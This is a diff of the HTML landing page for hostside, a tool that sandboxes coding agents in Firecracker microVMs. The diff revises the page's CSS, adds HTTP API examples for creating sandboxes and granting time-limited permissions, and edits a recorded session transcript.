   :root[data-theme="dark"] #player[data-callout="teal"] .pl-card .pl-capt.held { background: rgb(235 184 101 / .2); box-shadow: inset 0 0 0 1px rgb(235 184 101 / .6); }
@@ -849,21 +815,25 @@
   #player[data-callout="cinema"] .pl-cap > .pl-card:has(.pl-also) { max-width: min(100%, 740px); }
   #player[data-callout="cinema"] :is(.pl-hcap, .pl-cap) > .pl-card.on { transform: none; }
   #player[data-callout="cinema"] :is(.pl-hcap, .pl-cap) > .pl-card::after { display: none; }
-  #player[data-callout="cinema"] .pl-card .pl-hwho, #player[data-callout="cinema"] .pl-card .pl-who { display: flex; margin-bottom: 10px; font: 600 11px/1 var(--mono); letter-spacing: .22em; text-transform: uppercase; color: color-mix(in srgb, var(--ink) 60%, transparent); }
-  #player[data-callout="cinema"] .pl-card .pl-hwho::before, #player[data-callout="cinema"] .pl-card .pl-who::before { width: 7px; height: 7px; background: var(--a); }
   #player[data-callout="cinema"] .pl-hcap p, #player[data-callout="cinema"] .pl-cap p { font-family: var(--sans); font-weight: 360; font-size: clamp(21px, 1.95vw, 30px); line-height: 1.2; letter-spacing: -.014em; color: var(--ink); max-width: 56ch; }
   #player[data-callout="cinema"] .pl-card .pl-capt { background: color-mix(in srgb, var(--ink) 8%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, var(--ink) 22%, transparent); color: var(--ink); }
   #player[data-callout="cinema"] .pl-card .pl-capt.held { background: color-mix(in srgb, #c98a1e 16%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, #b9770a 48%, transparent); }
   #player[data-callout="cinema"] .pl-card .pl-lit { background: color-mix(in srgb, var(--ink) 8%, transparent); }
-  @media (max-width: 860px) {   /* phones: the captions are in flow, after what they describe; no veil is needed on the page's own ground */
-    #player[data-callout="cinema"] :is(.pl-hcap, .pl-cap) { padding: 18px 2px 4px; background: none; }
-    #player[data-callout="cinema"] .pl-cap { position: static; order: 6; }
-    #player[data-callout="cinema"] .pl-hcap p, #player[data-callout="cinema"] .pl-cap p { font-size: 19px; }
+  /* On short phones the badges push the test result off screen. The transcript lists the tools. */
+  @media (max-width: 540px) and (max-height: 760px) {
+    #player .pl-also { display: none; }
+  }
+  /* Keep the caption in view above the terminal and any config excerpt. */
+  @media (max-width: 860px) {
+    #player[data-callout="cinema"] :is(.pl-hcap, .pl-cap) { position: static; order: 0; padding: 0; background: none; }
+    #player[data-callout="cinema"] :is(.pl-hcap, .pl-cap):not(.on),
+    #player[data-callout="cinema"] .pl-card:not(.on) { display: none; }
+    #player[data-callout="cinema"] :is(.pl-hcap, .pl-cap) > .pl-card { padding: 10px 14px; width: 100%; box-shadow: none; }
+    #player[data-callout="cinema"] .pl-hcap p, #player[data-callout="cinema"] .pl-cap p { font-size: 18px; }
   }
 @media (prefers-color-scheme: dark) {
-    :root:not([data-theme="light"]) #player[data-callout="teal"] .pl-card, :root:not([data-theme="light"]) #player[data-callout="teal"] .pl-card[data-a] { --a: #6cc3c6; --ink2: #e6f5f5; color: #e6f5f5;
+    :root:not([data-theme="light"]) #player[data-callout="teal"] .pl-card { --a: #6cc3c6; --ink2: #e6f5f5; color: #e6f5f5;
       background: color-mix(in srgb, #4aa3aa 22%, rgb(20 28 30 / .9)); border: 1px solid color-mix(in srgb, #4aa3aa 58%, transparent); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .62), 0 2px 6px rgb(0 0 0 / .32); }
-    :root:not([data-theme="light"]) #player[data-callout="teal"] .pl-card .pl-hwho, :root:not([data-theme="light"]) #player[data-callout="teal"] .pl-card .pl-who { color: #a9d3d5; }
     :root:not([data-theme="light"]) #player[data-callout="teal"] .pl-card .pl-capt { background: rgb(255 255 255 / .10); box-shadow: inset 0 0 0 1px rgb(184 232 234 / .38); color: #e6f5f5; }
     :root:not([data-theme="light"]) #player[data-callout="teal"] .pl-card .pl-capt svg { color: #6cc3c6; }
     :root:not([data-theme="light"]) #player[data-callout="teal"] .pl-card .pl-capt.held { background: rgb(235 184 101 / .2); box-shadow: inset 0 0 0 1px rgb(235 184 101 / .6); }
@@ -950,7 +920,7 @@
   .cmp .cmp-pt { margin: 6px 0 14px; max-width: 44em; color: var(--muted); font-size: 15px; }
   .cmp .src { margin: 12px 0 0; }
   .matrix .nl { display: block; margin-bottom: 7px; } .matrix .nl:last-child { margin-bottom: 0; } .matrix .nl b { font-weight: 700; }
-  /* chapters: six, each with its own title; a hover label on every dash; no speaker labels on the callouts */
+  /* chapters: three, each with its own title; a hover label on every dash; no speaker labels on the callouts */
   @media (hover: none), (pointer: coarse) { .pl-tip { display: none; } }
   .pl-tip { position: fixed; z-index: 60; left: 0; top: 0; max-width: 240px; padding: 4px 9px 5px; border-radius: 6px; --tipbg: var(--ink); background: var(--tipbg); color: var(--paper); font: 500 12px/1.3 var(--sans); letter-spacing: .01em; pointer-events: none; opacity: 0; transition: opacity .12s ease-out; white-space: nowrap; }
   .pl-tip.on { opacity: 1; }
@@ -958,8 +928,7 @@
   .pl-tip.up::before { top: auto; bottom: -5px; border-top: 5px solid var(--tipbg, #222); border-bottom: 0; }
   .pl-keys .k-touch { display: none; }
   @media (hover: none), (pointer: coarse) { .pl-keys .k-hover { display: none; } .pl-keys .k-touch { display: inline; } }
-  .pl-card .pl-hwho, .pl-card .pl-who { display: none; }
-  #player .pl-card, #player .pl-card[data-a] { --a: var(--brand); }
+  #player .pl-card { --a: var(--brand); }
   @media (prefers-reduced-motion: reduce) { .pl-about::details-content { transition: none; } .pl-about summary svg { transition: none; } }
   .page .pl-again { all: unset; cursor: pointer; font: 600 13px/1.4 var(--sans); letter-spacing: .06em; text-decoration: underline; text-underline-offset: 3px; color: var(--ink); }
   .pl-ctl { display: flex; align-items: center; gap: 6px; }
@@ -978,10 +947,9 @@
   .pl-bar { margin-top: -9px; padding: 8px 12px; min-height: 52px; gap: 8px 16px; border: 1px solid var(--rule); border-radius: 10px; background: color-mix(in srgb, var(--ink) 5%, var(--paper)); }
   .pl-bar .pl-keys { margin-left: auto; font-size: 12px; color: var(--muted); }
   @media (max-width: 860px) { .pl-bar .pl-keys { margin-left: 0; order: 4; flex-basis: 100%; } }
-  /* for people who would rather read than watch: the features, as text */
+  /* feature summary */
   .pl-feats { margin: 10px 0 2px; padding-top: 18px; border-top: 1px solid var(--rule); }
-  .pl-feats > h3 { margin: 0; font: 700 22px/1.25 var(--display); letter-spacing: var(--h-ls); color: var(--ink); }
-  .pl-feats > .pl-feats-lede { margin: 4px 0 20px; font: 400 17px/1.5 var(--sans); color: var(--muted); }
+  .pl-feats > h3 { margin: 0 0 20px; font: 700 22px/1.25 var(--display); letter-spacing: var(--h-ls); color: var(--ink); }
   .pl-feats-grid { list-style: none; margin: 0; padding: 0; display: grid; grid-template-columns: repeat(3, minmax(0, 1fr)); gap: 22px clamp(24px, 3.6vw, 48px); }
   .pl-feats-grid li { border-top: 1px solid var(--rule); padding-top: 12px; min-width: 0; }
   .pl-feats-grid h4 { margin: 0 0 5px; font: 700 16px/1.3 var(--sans); color: var(--ink); }
@@ -1093,7 +1061,7 @@
     #player .pl-stage[data-shot="vm"] .pl-hscreen { max-height: calc(var(--stage) - 176px); }
     #player .pl-stage[data-shot="solo"] .pl-stack { left: 56%; }
     #player .pl-hscreen { margin-top: 0; }
-    #player .pl-stage[data-shot="solo"] .pl-what { max-width: clamp(8ch, calc(48vw - 47ch), 24ch); }
+    #player .pl-stage[data-shot="solo"] .pl-what { max-width: clamp(8ch, calc(90vw - 52ch), 62ch); }
     #player .pl-vin { padding-top: 24px; }
   }
   @media (max-width: 860px) {
@@ -1135,10 +1103,58 @@
   }
   @media (max-width: 540px) {
     .pl-head .pl-duration { font-size: 11px; }
-    #player:not(.is-poster) .pl-head h2 { position: absolute; clip-path: inset(100%); width: 1px; height: 1px; overflow: hidden; }
     .pl-head .pl-transport { width: 100%; }
     .pl-count { flex: 1; }
     #player .pl-chhead { letter-spacing: .04em; }
+  }
+  /* The API examples and the recorded session share the player heading. */
+  .pl-views { display: flex; gap: 2px; background: var(--ground); border-radius: 8px; padding: 3px; }
+  .pl-views[hidden] { display: none; }
+  .pl-views button { background: transparent; border: 0; border-radius: 6px; font-size: 14px; padding: 8px 12px; }
+  .pl-views button:hover:not([aria-pressed="true"]) { color: var(--brand); }
+  #player.api-view > :is(.pl-stage, .pl-prog, .pl-bar, .pl-text),
+  #player.api-view .pl-head > :is(.pl-transport, .pl-duration) { display: none; }
+  #api { order: 3; scroll-margin-top: 122px; min-width: 0; }
+  #api h3 { margin: 10px 0 4px; font-size: clamp(21px, 2vw, 28px); letter-spacing: var(--h-ls); }
+  #api p { margin: 0; font-size: 16px; line-height: 1.45; color: var(--muted); text-wrap: pretty; }
+  #api code { overflow-wrap: anywhere; color: var(--ink); }
+  #api a, .intro .why a { text-underline-offset: 3px; }
+  .api-actions { display: grid; grid-template-columns: repeat(6, minmax(0, 1fr)); gap: 5px; margin: 22px 0 16px; }
+  .api-actions button { padding: 10px 3px; border: 0; border-bottom: 3px solid var(--rule); border-radius: 0; }
+  .api-actions button:hover, .api-actions button[aria-pressed="true"] { color: var(--brand); border-color: currentColor; background: var(--paper); }
+  .api-actions:empty { display: none; }
+  .api-pair { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); margin: 16px 0; gap: 12px; }
+  .api-pair pre, .api-curl pre { margin: 0; padding: clamp(12px, 1.5vw, 22px); background: var(--ground); color: var(--ink); border-radius: 10px; font: 450 clamp(13px, 1.1vw, 16px)/1.55 var(--mono); white-space: pre-wrap; overflow-wrap: anywhere; }
+  .api-pair pre:first-child, .api-curl pre { background: #202530; color: #f4f3ee; }
+  .api-curl { margin: 16px 0; font-size: 15px; }
+  .api-curl summary { cursor: pointer; font-weight: 650; }
+  .api-curl pre { margin-top: 10px; }
+  .api-pair pre:last-child { --t-str: var(--ink); --t-var: var(--ink); --t-num: var(--ask); }
+  .api-pair b { color: var(--ask); display: inline-block; max-width: 100%; margin-bottom: 8px; font-weight: 650; }
+  .api-pair pre:first-child b { color: #a7c5ff; }
+  .api-pair strong { background: color-mix(in srgb, currentColor 14%, transparent); border-radius: 3px; }
+  .api-time:not([hidden]) { display: block; margin-top: 12px; font-size: 15px; }
+  .api-time select { margin-left: 4px; font: inherit; border: 1px solid var(--rule); border-radius: 5px; background: var(--paper); color: var(--ink); padding: 5px; }
+  #api .api-links { display: flex; gap: 8px 24px; flex-wrap: wrap; color: var(--ink); font-size: 15px; }
+  @media (max-width: 860px) {
+    .api-actions { grid-template-columns: repeat(3, minmax(0, 1fr)); margin-top: 12px; }
+    .api-actions button { font-size: 13px; }
+    .api-pair { grid-template-columns: minmax(0, 1fr); gap: 8px; }
+    #api p { font-size: 15px; }
+    #player .pl-views button { font-size: 13px; padding: 8px; }
+  }
+  @media (max-width: 700px) {
+    #player .pl-head .pl-duration { display: none; }
+    #player .pl-head .pl-transport { flex-basis: 100%; }
+    #player .pl-count { margin-right: auto; }
+    #player .pl-views { margin-left: auto; }
+    #player .pl-cover .pl-play .pl-eta:not([hidden]) { display: inline; color: inherit; font: 400 12px/1.2 var(--sans); letter-spacing: normal; text-transform: none; }
+    #player .pl-cover .pl-play { font-size: 15px; white-space: nowrap; gap: 6px; padding-inline: 12px; }
+  }
+  @media (max-width: 380px) {
+    #player .pl-head h2 { font-size: 19px; }
+    #player .pl-views button { padding-inline: 5px; }
+    #player .pl-cover .pl-play .pl-eta:not([hidden]) { display: none; }
   }
 </style>
 </head>
@@ -1205,7 +1221,7 @@
     <div class="intro" id="why" aria-labelledby="h-why">
       <h2 class="lead" id="h-why">Run coding agents in Firecracker microVMs without giving them credentials or direct network access.</h2>
       <div class="why">
-        <p>Give an agent permission to read tickets, but only let it write when you say so. Grant access for ten minutes, or revoke it immediately. The credentials stay on your host.</p>
+        <p>Use the CLI or HTTP API to manage safe sandboxes for your agents and tasks. Grant each one the capabilities it needs, such as calling a model or opening a pull request, and revoke them at any time. The credentials stay on your host.</p>
       </div>
       <div class="foot-hero">
         <p class="cta"><a class="btn" href="./docs/quickstart.html">Read the quickstart <span aria-hidden="true">→</span></a><a class="btn ghost" href="#player" data-go="player"><svg width="11" height="12" viewBox="0 0 11 12" aria-hidden="true"><path d="M1 0 11 6 1 12Z" fill="currentColor"/></svg> See a real session</a></p>
@@ -1222,19 +1238,23 @@
     <div class="shard l mid-l" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
     <section class="player linebox is-poster" id="player" aria-labelledby="h-player">
       <div class="pl-head"><h2 id="h-player">See it run</h2>
-        <span class="pl-duration">step through · about 3½ minutes</span>
+        <div class="pl-views" role="group" aria-label="Demo view" hidden>
+          <button type="button" data-view="session" aria-pressed="true">CLI session</button>
+          <button type="button" data-view="api" aria-pressed="false">HTTP API</button>
+        </div>
+        <span class="pl-duration">step through · about a minute</span>
         <div class="pl-transport"><span class="pl-count"></span>
           <button type="button" class="pl-step pl-prev" title="Previous step" aria-label="Previous step"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linejoin="round" aria-hidden="true"><path d="M4 3v14M16 4l-9 6 9 6Z"/></svg></button>
-          <button type="button" class="pl-play" data-mode="play"><svg viewBox="0 0 16 16" aria-hidden="true"><g class="ic-pause"><rect x="4" y="3" width="2.8" height="10" rx=".8"/><rect x="9.2" y="3" width="2.8" height="10" rx=".8"/></g><path class="ic-play" d="M5 3.2v9.6a.5.5 0 0 0 .77.42l7.4-4.8a.5.5 0 0 0 0-.84l-7.4-4.8A.5.5 0 0 0 5 3.2z"/></svg><span class="pl-playl">Play the session</span><small class="pl-eta">about 3½ minutes</small></button>
+          <button type="button" class="pl-play" data-mode="play"><svg viewBox="0 0 16 16" aria-hidden="true"><g class="ic-pause"><rect x="4" y="3" width="2.8" height="10" rx=".8"/><rect x="9.2" y="3" width="2.8" height="10" rx=".8"/></g><path class="ic-play" d="M5 3.2v9.6a.5.5 0 0 0 .77.42l7.4-4.8a.5.5 0 0 0 0-.84l-7.4-4.8A.5.5 0 0 0 5 3.2z"/></svg><span class="pl-playl">Play the session</span><small class="pl-eta">about a minute</small></button>
           <button type="button" class="pl-step pl-forward" title="Next step" aria-label="Next step"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linejoin="round" aria-hidden="true"><path d="M16 3v14M4 4l9 6-9 6Z"/></svg></button>
         </div>
       </div>
       <div class="pl-prog" role="group" aria-label="Demo chapters and steps"></div>
-      <div class="pl-stage poster" id="pl-stage" role="group" aria-label="Animated presentation of a recorded hostside session">
+      <div class="pl-stage poster" id="pl-stage" role="group" aria-label="Highlights of a recorded hostside session with shortened commands">
         <div class="pl-poster"><div class="pl-cover">
-            <small>Recorded with pi · ticket HS-222</small>
-            <h3>An agent fixes a ticket. Then we test the wall.</h3>
-            <p>It reads the ticket through a capability (a named operation the host performs with its own key), fixes the bug and commits, inside a Firecracker microVM. Then, by hand, we try an outside call and a force-push, and look for a key. The sandbox refuses the first two and holds no key to find.</p>
+            <small>Session highlights · pi · HS-222</small>
+            <h3>The agent can read the ticket. Can it reply?</h3>
+            <p>We ask our coding agent to pick up a task. It starts with read-only access to the tracker.</p>
           </div>
           <svg aria-hidden="true" class="pl-cover-art" viewBox="0 0 700 148" preserveAspectRatio="none" fill="none" stroke-width=".8" stroke-opacity=".53"><path stroke="#85a5ff" d="M-5 8.0 C132 222.0 210 -48.0 390 67 S550 -68.0 700 111.0"/><path stroke="#85a5ff" d="M-5 10.9 C132 210.3 210 -39.4 390 67 S550 -55.1 700 101.7"/><path stroke="#85a5ff" d="M-5 13.7 C132 198.6 210 -30.9 390 67 S550 -42.3 700 92.4"/><path stroke="#85a5ff" d="M-5 16.6 C132 186.9 210 -22.3 390 67 S550 -29.4 700 83.1"/><path stroke="#85a5ff" d="M-5 19.4 C132 175.1 210 -13.7 390 67 S550 -16.6 700 73.9"/><path stroke="#85a5ff" d="M-5 22.3 C132 163.4 210 -5.1 390 67 S550 -3.7 700 64.6"/><path stroke="#85a5ff" d="M-5 25.1 C132 151.7 210 3.4 390 67 S550 9.1 700 55.3"/><path stroke="#85a5ff" d="M-5 28.0 C132 140.0 210 12.0 390 67 S550 22.0 700 46.0"/><path stroke="#85a5ff" d="M-5 30.9 C132 128.3 210 20.6 390 67 S550 34.9 700 36.7"/><path stroke="#85a5ff" d="M-5 33.7 C132 116.6 210 29.1 390 67 S550 47.7 700 27.4"/><path stroke="#85a5ff" d="M-5 36.6 C132 104.9 210 37.7 390 67 S550 60.6 700 18.1"/><path stroke="#85a5ff" d="M-5 39.4 C132 93.1 210 46.3 390 67 S550 73.4 700 8.9"/><path stroke="#85a5ff" d="M-5 42.3 C132 81.4 210 54.9 390 67 S550 86.3 700 -0.4"/><path stroke="#85a5ff" d="M-5 45.1 C132 69.7 210 63.4 390 67 S550 99.1 700 -9.7"/><path stroke="#85a5ff" d="M-5 48.0 C132 58.0 210 72.0 390 67 S550 112.0 700 -19.0"/><path stroke="#76e4d3" d="M-5 34.0 C132 206.0 210 -22.0 390 76 S550 -46.0 700 153.0"/><path stroke="#76e4d3" d="M-5 36.9 C132 194.3 210 -13.4 390 76 S550 -33.1 700 143.7"/><path stroke="#76e4d3" d="M-5 39.7 C132 182.6 210 -4.9 390 76 S550 -20.3 700 134.4"/><path stroke="#76e4d3" d="M-5 42.6 C132 170.9 210 3.7 390 76 S550 -7.4 700 125.1"/><path stroke="#76e4d3" d="M-5 45.4 C132 159.1 210 12.3 390 76 S550 5.4 700 115.9"/><path stroke="#76e4d3" d="M-5 48.3 C132 147.4 210 20.9 390 76 S550 18.3 700 106.6"/><path stroke="#76e4d3" d="M-5 51.1 C132 135.7 210 29.4 390 76 S550 31.1 700 97.3"/><path stroke="#76e4d3" d="M-5 54.0 C132 124.0 210 38.0 390 76 S550 44.0 700 88.0"/><path stroke="#76e4d3" d="M-5 56.9 C132 112.3 210 46.6 390 76 S550 56.9 700 78.7"/><path stroke="#76e4d3" d="M-5 59.7 C132 100.6 210 55.1 390 76 S550 69.7 700 69.4"/><path stroke="#76e4d3" d="M-5 62.6 C132 88.9 210 63.7 390 76 S550 82.6 700 60.1"/><path stroke="#76e4d3" d="M-5 65.4 C132 77.1 210 72.3 390 76 S550 95.4 700 50.9"/><path stroke="#76e4d3" d="M-5 68.3 C132 65.4 210 80.9 390 76 S550 108.3 700 41.6"/><path stroke="#76e4d3" d="M-5 71.1 C132 53.7 210 89.4 390 76 S550 121.1 700 32.3"/><path stroke="#76e4d3" d="M-5 74.0 C132 42.0 210 98.0 390 76 S550 134.0 700 23.0"/><path stroke="#dea1fd" d="M-5 60.0 C132 190.0 210 4.0 390 85 S550 -24.0 700 195.0"/><path stroke="#dea1fd" d="M-5 62.9 C132 178.3 210 12.6 390 85 S550 -11.1 700 185.7"/><path stroke="#dea1fd" d="M-5 65.7 C132 166.6 210 21.1 390 85 S550 1.7 700 176.4"/><path stroke="#dea1fd" d="M-5 68.6 C132 154.9 210 29.7 390 85 S550 14.6 700 167.1"/><path stroke="#dea1fd" d="M-5 71.4 C132 143.1 210 38.3 390 85 S550 27.4 700 157.9"/><path stroke="#dea1fd" d="M-5 74.3 C132 131.4 210 46.9 390 85 S550 40.3 700 148.6"/><path stroke="#dea1fd" d="M-5 77.1 C132 119.7 210 55.4 390 85 S550 53.1 700 139.3"/><path stroke="#dea1fd" d="M-5 80.0 C132 108.0 210 64.0 390 85 S550 66.0 700 130.0"/><path stroke="#dea1fd" d="M-5 82.9 C132 96.3 210 72.6 390 85 S550 78.9 700 120.7"/><path stroke="#dea1fd" d="M-5 85.7 C132 84.6 210 81.1 390 85 S550 91.7 700 111.4"/><path stroke="#dea1fd" d="M-5 88.6 C132 72.9 210 89.7 390 85 S550 104.6 700 102.1"/><path stroke="#dea1fd" d="M-5 91.4 C132 61.1 210 98.3 390 85 S550 117.4 700 92.9"/><path stroke="#dea1fd" d="M-5 94.3 C132 49.4 210 106.9 390 85 S550 130.3 700 83.6"/><path stroke="#dea1fd" d="M-5 97.1 C132 37.7 210 115.4 390 85 S550 143.1 700 74.3"/><path stroke="#dea1fd" d="M-5 100.0 C132 26.0 210 124.0 390 85 S550 156.0 700 65.0"/></svg>
         </div>
@@ -1244,7 +1264,7 @@
             <div class="pl-hscreen" aria-hidden="true"></div>
           </div>
           <div class="pl-under">
-            <div class="pl-hcap" aria-live="polite"><div class="pl-card"><span class="pl-hwho"></span><p></p></div><div class="pl-card"><span class="pl-hwho"></span><p></p></div></div>
+            <div class="pl-hcap" aria-live="polite"><div class="pl-card"><p></p></div><div class="pl-card"><p></p></div></div>
             <aside class="term pl-file" aria-label="The file whose lines decide this moment" aria-hidden="true"><div class="pl-fpath"></div><ol class="pl-lines"></ol></aside>
           </div>
         </div>
@@ -1256,35 +1276,153 @@
         <div class="term vm pl-vm" tabindex="0" role="group" aria-label="Your agent, in the microVM: a summary of its session, with quoted lines.">
           <div class="chrome"><i></i><i></i><i></i><span class="pl-cl">agent session · summary</span></div>
           <div class="pl-vscroll" aria-hidden="true"><div class="pl-vin"></div></div>
-          <div class="pl-cap" aria-live="polite"><div class="pl-card"><span class="pl-who"></span><p></p></div><div class="pl-card"><span class="pl-who"></span><p></p></div></div>
+          <div class="pl-cap" aria-live="polite"><div class="pl-card"><p></p></div><div class="pl-card"><p></p></div></div>
         </div>
         </div>
         <svg class="pl-link" aria-hidden="true"><path d=""/><circle cx="0" cy="0" r="3.5"/></svg>
       </div>
             <div class="pl-bar pl-hint"><div class="pl-ctl"><button type="button" class="pl-again">Restart</button></div><span class="pl-keys"><span class="k-hover">← Back · → Skip · P Play or pause</span><span class="k-touch">Tap to skip a step or choose a dash to jump</span></span></div>
+      <section id="api" aria-labelledby="api-title">
+        <h3 id="api-title">Run a sandbox from your app</h3>
+        <p>Your app sends HTTP over a Unix socket such as <code>/run/hostside/dev/api.sock</code>. Examples show selected response fields.</p>
+        <div class="api-actions" role="group" aria-label="API examples"></div>
+        <div class="api-examples" aria-live="polite">
+          <article>
+            <h4>Create a sandbox</h4>
+            <p>Start from an environment with pi and the project installed. Grant access to the model and read-only access to the tracker.</p>
+            <div class="api-pair">
+              <pre><b>POST /v1/sandboxes</b>
+{
+  "task": "HS-222",
+  "source": {"environment": "hostside"},
+  "timeout_ms": 2400000,
+  "profile": "deny-all",
+  "grants": ["model.openrouter", "tracker.read"]
+}</pre>
+              <pre><b>201 Created</b>
+{
+  "name": "sw-dev-1",
+  "status": "running",
+  "cwd": "/work/sandbox"
+}</pre>
+            </div>
+            <details class="api-curl"><summary>The same request with curl</summary>
+            <pre>curl --unix-socket /run/hostside/dev/api.sock http://localhost/v1/sandboxes -d '{
+  "task": "HS-222",
+  "source": {"environment": "hostside"},
+  "timeout_ms": 2400000,
+  "profile": "deny-all",
+  "grants": ["model.openrouter", "tracker.read"]
+}'</pre></details>
+          </article>
+          <article>
+            <h4>Run the agent</h4>
+            <p>Use the sandbox name from the first response. With <code>detach</code>, your worker gets a command ID immediately and can pick up the logs later.</p>
+            <div class="api-pair">
+              <pre><b>POST /v1/sandboxes/sw-dev-1/commands</b>
+{
+  "command": "pi",
+  "args": ["-p", "Fix HS-222 and run the tests."],
+  "detach": true
+}</pre>
+              <pre><b>200 OK</b>
+{
+  "id": "c-1",
+  "status": "running"
+}</pre>
+            </div>
+          </article>
+          <article>
+            <h4>Stream logs</h4>
+            <p>Follow <code>c-1</code> from another process. Each line is a JSON object. The last line tells your worker how the command finished.</p>
+            <div class="api-pair">
+              <pre><b>GET /v1/sandboxes/sw-dev-1/commands/c-1/logs</b></pre>
+              <pre><b>200 OK · NDJSON</b>
+{"stream":"stdout","data":"All 58 tests pass.\n"}
+{"exit_code":0,"duration_ms":48320,"timed_out":false}</pre>
+            </div>
+          </article>
+          <article>
+            <h4>Check access</h4>
+            <p>See which calls the host allowed or refused. Here the agent read the ticket, but a test write failed because the sandbox lacked <code>tracker.write</code>.</p>
+            <div class="api-pair">
+              <pre><b>GET /v1/sandboxes/sw-dev-1/network</b></pre>
+              <pre><b>200 OK</b>
+{
+  "live": true,
+  "caps": {
+    "tracker.read": {"granted": 5},
+    "tracker.write": {
+      "granted": 0,
+      "refused": {"not_granted": 1}
+    }
+  }
+}</pre>
+            </div>
+          </article>
+          <article>
+            <h4>Allow writes</h4>
+            <p>A <a href="./docs/spec.html#trusted-clients">trusted client</a> with permission to add grants can enable writes while the VM runs. <code>PUT</code> replaces the grant list and its time limits.</p>
+            <label class="api-time" hidden>Write access at 22:20 UTC for
+              <select><option value="1">1 minute</option><option value="10" selected>10 minutes</option><option value="30">30 minutes</option></select>
+            </label>
+            <div class="api-pair">
+              <pre><b>PUT /v1/sandboxes/sw-dev-1/grants</b>
+{
+  "grants": [
+    "model.openrouter",
+    "tracker.read",
+    "tracker.write"
+  ],
+  "for_ms": {"tracker.write": <strong id="api-ms">600000</strong>}
+}</pre>
+              <pre><b>200 OK</b>
+{
+  "until": {
+    "tracker.write": "<strong id="api-end">2026-12-20T22:30:00.000Z</strong>"
+  }
+}</pre>
+            </div>
+          </article>
+          <article>
+            <h4>Check expiry</h4>
+            <p>After the deadline, <code>tracker.write</code> drops off the list automatically. The agent can still read tickets.</p>
+            <div class="api-pair">
+              <pre><b>GET /v1/sandboxes/sw-dev-1</b></pre>
+              <pre><b>200 OK</b>
+{
+  "name": "sw-dev-1",
+  "status": "running",
+  "grants": ["model.openrouter", "tracker.read"]
+}</pre>
+            </div>
+          </article>
+        </div>
+        <p class="api-links"><a href="./docs/spec.html#the-brokers-own-api-v1">API reference →</a><a href="./docs/walkthroughs.html#5-narrow-while-working-wider-to-publish">Python walkthrough →</a></p>
+      </section>
       <!-- BEGIN TRANSCRIPT (generated by build-story-hs3.py from the same data as the player; do not edit by hand) -->
 <details class="pl-about pl-text" id="pl-text" open>
-<summary><span>Read this session as text</span><svg viewBox="0 0 12 12" aria-hidden="true"><path d="M3 4.5l3 3 3-3" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg></summary>
+<summary><span>Read the full session and original commands</span><svg viewBox="0 0 12 12" aria-hidden="true"><path d="M3 4.5l3 3 3-3" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg></summary>
 <div class="pl-aboutin pl-tx">
 <p class="pl-facts">Recorded 2026-12-20 · hostside 0.2.0 (ebc9ae5) · pi with DeepSeek flash</p>
-<p>This is a real session, recorded once on a real install, then summarised. Commands are shown as they were typed, except that sandbox and environment names are shortened (the sandbox is called sw-demo-NNNN on the host; the environment hostside-demo) and the two prompts given to the agent are cut short on the screen (they are whole here). Where output is shortened, a line holding only an ellipsis marks it. In the animation the agent’s own session is summarised, one line for each thing it did, with a few lines quoted from it. The commands marked “By hand” were typed by a person recording the session, not by the agent.</p>
-<h4>Sandbox recipes</h4>
-<p>A project's <code>.hostside/env</code> recipe says what its sandbox needs.</p>
+<p>The demo shortens commands and prompts. We ran <code>hostside up --hold tracker.write</code> so we could grant write access later. “Typed by hand” marks our commands, including the write test. We shortened the recorded names (<code>sw-demo-NNNN</code> and <code>hostside-demo</code>) and marked omitted output with an ellipsis (…).</p>
+<h4>Read the recipe</h4>
+<p>This project needs a model and a ticket tracker.</p>
 <ol start="1">
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ sed -n &#x27;/^\[sandbox\]/,/^keep/p&#x27; .hostside/env/recipe.toml</code></pre>
-<p>The project's recipe says what the sandbox needs.</p></li>
+<p>The project’s recipe lists the permissions it needs.</p></li>
 <li><p><b>hostside printed:</b></p><pre><code>[sandbox]
 profile = &quot;deny-all&quot;
 grants  = [&quot;model.openrouter&quot;, &quot;tracker.read&quot;]
 …</code></pre>
-<p>The profile is <code>deny-all</code>: the sandbox can reach no hostname at all, so the model and the tracker go only through capabilities.</p></li>
+<p><code>deny-all</code> blocks outbound connections. The host handles model and ticket requests.</p></li>
 </ol>
-<h4>MicroVM isolation</h4>
-<p><code>hostside up</code> starts a Firecracker microVM with no network device and no keys.</p>
+<h4>Start the VM</h4>
+<p>Start a Firecracker microVM with read-only access to the tracker.</p>
 <ol start="3">
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside up --hold tracker.write</code></pre>
-<p>We bring up a new microVM for the project, with its build environment ready to go.</p></li>
-<li><p>And we allow only what it needs for now: reading the ticket. Writing is held back.</p></li>
+<p><code>hostside up</code> starts a fresh microVM for this project.</p></li>
+<li><p><code>--hold</code> keeps the tracker read-only.</p></li>
 <li><p><b>hostside printed:</b></p><pre><code>…
 CAPABILITY        FOR          STATE   FROM  WHAT
 model.openrouter  the sandbox  needed  you   the agent&#x27;s model; the key stays on the host
@@ -1298,23 +1436,23 @@ tracker.write     POST, DELETE  https://mcp.atlassian.com/v2/mcp                
 …
 They go to the host. Keys stay on the host and are never put in a sandbox.
 Send them? Only &quot;yes&quot; approves this list as it is now: yes</code></pre>
-<p>What the sandbox will get, and where each key lives. One <code>yes</code> approves the list; the keys stay on the host.</p></li>
+<p>We approve the list. The keys stay on the host.</p></li>
 <li><p><b>hostside printed:</b></p><pre><code>hostside: environment hostside  build 70  unchanged
 sandbox sw-dev-1  made  ·  session ends in 39m58s  ·  kept; workspace expires 1d after it stops
 To sw-dev-1 ·  * [new branch]      HEAD -&gt; main · made a shallow repository in /work/sandbox with 20 commits of history · sw-dev-1 has main checked out
 sw-dev-1
 hostside shell sw-dev-1</code></pre>
-<p>A Firecracker microVM starts with your checkout and the built environment. No network device, no keys. The environment was built once and is reused until the project's dependencies change.</p>
+<p>The VM has our checkout and build tools, but no network device.</p>
